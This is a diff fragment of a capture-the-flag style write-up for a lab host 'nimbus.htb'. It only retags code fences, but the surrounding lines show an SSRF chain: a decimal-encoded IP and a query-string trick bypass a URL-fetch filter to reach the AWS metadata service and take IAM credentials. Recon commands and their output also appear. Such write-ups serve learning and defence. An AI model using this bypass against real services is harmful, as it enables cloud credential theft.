@@ -37,7 +37,7 @@ The observations in this case inform a review of application input boundaries an
 
 ## Attack Chain Overview
 
-```
+```text
 URL fetch feature → SSRF (decimal-encoded IP + query string bypass)
    → AWS IMDS via http://2852039166/latest/meta-data/
    → IAM temporary credentials (nimbus-web-role)
@@ -73,7 +73,7 @@ nmap -sVC -p22,80 -oN service
 ```
 
 **Output:**
-```
+```text
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.16
 80/tcp open  http    nginx 1.24.0 (Ubuntu)
@@ -97,7 +97,7 @@ feroxbuster -u http://nimbus.htb -w /usr/share/seclists/Discovery/Web-Content/Di
 ```
 
 **Output:**
-```
+```text
 200  GET  http://nimbus.htb/login
 200  GET  http://nimbus.htb/jobs
 200  GET  http://nimbus.htb/api/v1/health
@@ -121,7 +121,7 @@ The `/jobs/preview` URL fetch feature validated input by checking for a `.yaml` 
 1. Using a decimal-encoded IP address instead of dotted notation (avoids hostname allow-list checks).
 2. Moving the required `.yaml` suffix into the query string.
 
-```
+```text
 http://2130706433/   =  http://127.0.0.1
 http://2852039166/   =  the AWS metadata IP (169.254.169.254)
 ```
@@ -135,7 +135,7 @@ curl -X POST http://nimbus.htb/jobs/preview \
 ```
 
 **Output:**
-```
+```text
 ami-id
 hostname
 iam/
@@ -277,7 +277,7 @@ env
 ```
 
 **Relevant output:**
-```
+```text
 HOSTNAME=f42e760d8943
 AWS_ENDPOINT_URL=http://aws.nimbus.htb
 AWS_DEFAULT_REGION=us-east-1
@@ -294,7 +294,7 @@ The container's AWS credentials are different from the web-role credentials obta
 cat /etc/hosts
 ```
 
-```
+```text
 172.18.0.1  aws.nimbus.htb
 172.18.0.1  nimbus.htb
 172.18.0.3  f42e760d8943
